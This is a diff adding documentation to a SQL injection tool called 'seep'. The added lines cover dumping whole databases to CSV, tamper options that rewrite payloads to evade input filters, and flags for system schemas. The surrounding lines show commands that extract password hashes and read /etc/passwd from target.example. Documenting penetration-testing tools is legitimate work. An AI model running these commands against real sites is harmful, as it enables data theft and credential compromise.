@@ -83,7 +83,15 @@ seep -dump -D shop -T users -channel boolean "https://target.example/item?id=1"
 seep -is-dba -users -passwords "https://target.example/item?id=1"
 seep -sql-query "current_user" "https://target.example/item?id=1"
 seep -file-read /etc/passwd "https://target.example/item?id=1"
+seep -dump-all -D shop -csv -o shop.csv "https://target.example/item?id=1"
+seep -banner -tamper space2comment,randomcase "https://target.example/item?id=1"
 ```
+
+Payloads can be rewritten with `-tamper` to pass naive input filters while staying
+semantically identical: `space2comment` (spaces to `/**/`), `randomcase`, `equaltolike`
+(`=` to `LIKE`) and `versioned` (MySQL `/*! */`), applied in the order given to every
+request, detection and extraction alike. System databases and schemas are filtered from
+enumeration unless `-system` is passed.
 
 The engine (MySQL/MariaDB, PostgreSQL, Microsoft SQL Server, Oracle or SQLite) is
 fingerprinted from the target. Union pulls whole strings in band; error-based leaks them
@@ -102,6 +110,7 @@ current one.
 | `-tables` | Enumerate tables (scope with `-D`) |
 | `-columns` | Enumerate columns (needs `-D` and `-T`) |
 | `-dump` | Dump rows (needs `-T`, optional `-C`, bounded by `-start`/`-limit`) |
+| `-dump-all` | Dump every non-system table of the database |
 | `-users` / `-passwords` | Enumerate database accounts / password hashes |
 | `-is-dba` | Report whether the current user is an administrator |
 | `-sql-query` | Extract the scalar result of one SQL expression |
@@ -109,6 +118,9 @@ current one.
 | `-D` / `-T` / `-C` | Database, table, comma-separated columns |
 | `-start` / `-limit` | First row offset / maximum rows to dump (0 means all) |
 | `-channel` | Force a channel: `union`, `error`, `boolean` or `time` |
+| `-tamper` | Payload transforms: `space2comment`, `randomcase`, `equaltolike`, `versioned` |
+| `-system` | Include system databases and schemas in enumeration |
+| `-csv` | Render dumps as CSV |
 
 ### Options
 
